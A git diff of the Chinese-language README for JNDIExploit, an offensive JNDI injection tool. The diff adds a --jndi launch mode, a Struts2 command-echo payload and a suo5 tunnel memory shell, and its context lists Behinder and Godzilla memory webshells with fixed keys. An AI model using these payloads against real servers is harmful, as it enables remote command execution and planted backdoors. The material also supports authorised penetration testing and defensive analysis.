@@ -5,7 +5,7 @@
 使用 ```java -jar JNDIExploit-[version].jar -h``` 查看参数说明，其中 ```--ip``` 参数为必选参数
 
 ```
-Usage: java -jar JNDIExploit-[version].jar [options]
+Usage: java -jar JNDIExploit-[version].jar --jndi [options]
   Options:
   * -i,  --ip       Local ip address  (default: 0.0.0.0)
     -rP, --rmiPort  rmi bind port (default: 1099)
@@ -14,6 +14,12 @@ Usage: java -jar JNDIExploit-[version].jar [options]
     -g,  --gadgets   Show gadgets (default: false)
     -c,  --command  RMI this command
     -h,  --help     Show this help
+    --jndi start JNDImode
+```
+
+一般启动示例
+```
+java -jar JNDIExploit-[version].jar --jndi -i 127.0.0.1
 ```
 
 * 目前支持的所有 ```PayloadType``` 为
@@ -28,6 +34,7 @@ Usage: java -jar JNDIExploit-[version].jar [options]
     * ```ResinEcho```: Resin 命令执行回显, 通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
     * ```JettyEcho```: Jetty7,8,9版本命令执行回显, 通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
     * ```WindowsEcho```: Windows 命令执行回显, 只执行了whoami
+    * ```Struts2Echo```: Struts2 命令执行回显, 通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
     * ```LinuxEcho1```: Linux 命令执行回显, 只执行了id，
         + 原理是遍历当前进程 fd 目录下的所有和 socket 相关的 fd 文件，并输出结果;
         + 缺陷：1. 会影响同一时间点所有访问网站的用户（也会看到自定义回显的结果）; 2. 在8次左右有可能导致应用崩溃
@@ -85,7 +92,8 @@ Usage: java -jar JNDIExploit-[version].jar [options]
     - bx: 冰蝎内存马，```key: nu1ryyds```, ```Referer：https://nu1r.cn/```
     - gz: 哥斯拉内存马，```pass: nu1r```, ```Referer：https://nu1r.cn/```
     - gzraw: 哥斯拉 raw 类型的内存马, ```pass: nu1r```, ```Referer：https://nu1r.cn/```
-    - cmd: cmd命令回显内存马。
+    - cmd: cmd命令回显内存马
+    - sou5: suo5 隧道马
 - a：是否继承恶意类 AbstractTranslet
 - o：使用反射绕过
 - w：Windows下使用Agent写入
